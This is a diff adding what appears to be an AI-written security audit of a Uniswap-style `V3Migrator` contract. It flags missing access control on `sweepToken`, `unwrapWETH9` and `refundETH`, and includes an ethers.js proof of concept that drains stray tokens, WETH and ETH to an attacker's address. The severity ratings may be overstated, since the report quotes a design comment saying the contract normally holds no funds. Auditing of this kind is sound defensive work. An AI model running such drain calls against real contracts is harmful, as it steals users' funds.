@@ -1,0 +1,102 @@
+Based on my analysis of the provided smart contracts, I've identified several access control issues in the `Base` contract that the `V3Migrator` inherits from.
+
+## Access Control Issues Found
+
+### 1. `sweepToken` - Missing Access Control (Critical)
+
+**Location:** Base contract, `sweepToken` function
+
+```solidity
+function sweepToken(
+    address token,
+    uint256 minAmount,
+    address recipient
+) external payable {
+    uint256 all = IERC20(token).balanceOf(address(this));
+    require(all >= minAmount, 'WETH9 Not Enough');
+
+    if (all > 0) {
+        safeTransfer(token, recipient, all);
+    }
+}
+```
+
+**Issue:** This function has no access control - any external address can call it to drain any ERC20 token from the contract to any recipient address. While the comment states "normally this contract has no any erc20 token or eth after or before a transaction," this is not enforced. Any tokens accidentally sent to the contract or left in the contract due to edge cases can be stolen.
+
+### 2. `unwrapWETH9` - Missing Access Control (Critical)
+
+**Location:** Base contract, `unwrapWETH9` function
+
+```solidity
+function unwrapWETH9(uint256 minAmount, address recipient) external payable {
+    uint256 all = IWETH9(WETH9).balanceOf(address(this));
+    require(all >= minAmount, 'WETH9 Not Enough');
+
+    if (all > 0) {
+        IWETH9(WETH9).withdraw(all);
+        safeTransferETH(recipient, all);
+    }
+}
+```
+
+**Issue:** Same as `sweepToken` - no access control. Any caller can unwrap and drain all WETH9 from the contract to any arbitrary recipient address.
+
+### 3. `refundETH` - Missing Access Control (Medium)
+
+**Location:** Base contract, `refundETH` function
+
+```solidity
+function refundETH() external payable {
+    if (address(this).balance > 0) safeTransferETH(msg.sender, address(this).balance);
+}
+```
+
+**Issue:** No access control - any caller can drain the contract's ETH balance. While this sends to `msg.sender` rather than an arbitrary recipient, it still allows theft of ETH from the contract.
+
+## Proof of Concept
+
+```javascript
+// PoC: Stealing tokens from V3Migrator using sweepToken
+
+const { ethers } = require("ethers");
+
+// Setup
+const attacker = attackerWallet;
+const v3Migrator = new ethers.Contract(V3MigratorAddress, V3MigratorABI, attacker);
+
+// Scenario 1: Attacker steals accidentally sent tokens
+// Some user accidentally sends tokens to the V3Migrator contract
+await someToken.transfer(v3Migrator.address, ethers.utils.parseUnits("1000", 18));
+
+// Attacker calls sweepToken to steal those tokens
+await v3Migrator.sweepToken(
+    someToken.address,           // token address
+    0,                           // minAmount (0 to ensure success)
+    attacker.address             // recipient - attacker's address
+);
+
+// Result: Attacker receives 1000 tokens that were accidentally sent
+
+// Scenario 2: Attacker steals WETH9
+await v3Migrator.unwrapWETH9(
+    0,                // minAmount
+    attacker.address  // recipient
+);
+
+// Scenario 3: Attacker steals ETH
+await v3Migrator.refundETH();
+// ETH is sent to attacker's address
+```
+
+## Summary
+
+| # | Function | Severity | Issue |
+|---|----------|----------|-------|
+| 1 | `sweepToken` | Critical | No access control - anyone can drain any ERC20 token from the contract to any address |
+| 2 | `unwrapWETH9` | Critical | No access control - anyone can drain WETH9 from the contract to any address |
+| 3 | `refundETH` | Medium | No access control - anyone can drain ETH from the contract |
+
+**Recommendation:** These functions should either:
+1. Be restricted to only be callable within a `multicall` context (by checking that the call originated from `multicall`), or
+2. Add access control to ensure only the rightful owner of the tokens can claim them (e.g., by tracking deposits and only allowing withdrawal by the depositor), or
+3. At minimum, remove the arbitrary `recipient` parameter and always send to `msg.sender`, and add a modifier that restricts these functions to be called only via `multicall`.
